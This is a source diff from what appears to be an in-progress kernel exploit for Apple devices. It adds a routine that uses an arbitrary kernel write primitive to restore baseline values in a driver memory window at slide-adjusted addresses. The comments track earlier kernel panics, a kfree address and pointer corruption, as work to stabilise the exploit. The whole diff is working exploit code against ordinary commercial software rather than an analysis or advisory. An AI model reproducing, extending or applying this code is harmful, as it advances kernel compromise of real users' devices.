@@ -200,6 +200,7 @@ static NSData *BulkHostStatisticsCacheCopy(
 - (void)startWatchdog;
 - (void)stopWatchdog;
 - (void)smearSnapshotAgainstBaselineWithTag:(NSString *)tag;
+- (NSUInteger)smearRepairBaselineWithTag:(NSString *)tag;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
                              error:(NSError **)error;
 #if !KRW_SETUP_ONLY
@@ -566,7 +567,24 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     // scheduled S2 after it, so every run lost the snapshot to this
     // crash. Moved before, S2's diff lands in the fsync-durable log
     // before the dump can kill the session.
+    //
+    // beta52 -- the repair experiment (plan-handle-hunt candidate 2,
+    // verdict line: "KRW SMEAR non-zero qwords present -> next build =
+    // repair experiment"). beta51's S2 diff (8 changes: 5 pointers
+    // repinned -0x200000, the +0x228 counter, 2 node-list growths) shows
+    // the window is live driver-side state -- the redirect scratch itself
+    // (+0xd8/+0xe0 are its bind-range fields, aimed at base+0xf8) with
+    // three slots at +0x1e0/e8/f0 aimed at base+0x258 (= link 0xb887558,
+    // panic #11's kfree address). The bomb's far (offset 0x68) is zero
+    // at rest in both snapshots. So: S2 (diff) -> write the whole at-rest
+    // baseline back through the exact path (synchronous stores, no late
+    // store of its own) -> S2B (verify the write-back took and the driver
+    // did not rewrite during it). If the bomb's fuel is the window's
+    // repinned state, the repair kills it; S2B's diff proves the engine
+    // races (or does not) the write-back.
     [self smearSnapshotAgainstBaselineWithTag:@"S2"];
+    [self smearRepairBaselineWithTag:@"REPAIR"];
+    [self smearSnapshotAgainstBaselineWithTag:@"S2B"];
 
     // Keep-alive queue created + pre-warmed HERE, before carrier prep and
     // the first ANE load: panic #16 showed the keep-alive source (armed in
@@ -1119,6 +1137,36 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     [self emit:[NSString stringWithFormat:@"KRW SMEAR DIFF %@ done changes=%lu",
         tag, (unsigned long)changes]];
     sKRWSmearProgressTag = nil;
+}
+
+// beta52: write the whole at-rest baseline back into the window through
+// the exact path (synchronous stores -- the ack redirect and the gap
+// restore both prove it carries no late mapped store). Returns the number
+// of qwords written; failures log and do not stop the loop (a rejected
+// write is itself data).
+- (NSUInteger)smearRepairBaselineWithTag:(NSString *)tag {
+    const uint64_t base = kSmearWindowLinkStart + self.slide;
+    const size_t entryCount =
+        sizeof(kSmearBaseline) / sizeof(kSmearBaseline[0]);
+    NSUInteger wrote = 0;
+    for (size_t entry = 0; entry < entryCount; ++entry) {
+        const KRWSmearBaselineEntry *baseline = &kSmearBaseline[entry];
+        const uint64_t address = base + baseline->offset;
+        const uint64_t value = baseline->slideRelative
+            ? (uint64_t)(base + baseline->value)
+            : (uint64_t)baseline->value;
+        NSError *error = nil;
+        if ([self write64ExactAtAddress:address value:value error:&error]) {
+            ++wrote;
+        } else {
+            [self emit:[NSString stringWithFormat:
+                @"KRW SMEAR REPAIR +0x%03zx failed %@", baseline->offset,
+                error.localizedDescription ?: @"unknown"]];
+        }
+    }
+    [self emit:[NSString stringWithFormat:@"KRW SMEAR REPAIR %@ wrote=%lu/%lu",
+        tag, (unsigned long)wrote, (unsigned long)entryCount]];
+    return wrote;
 }
 
 - (BOOL)bulkReadAtAddress:(uint64_t)address
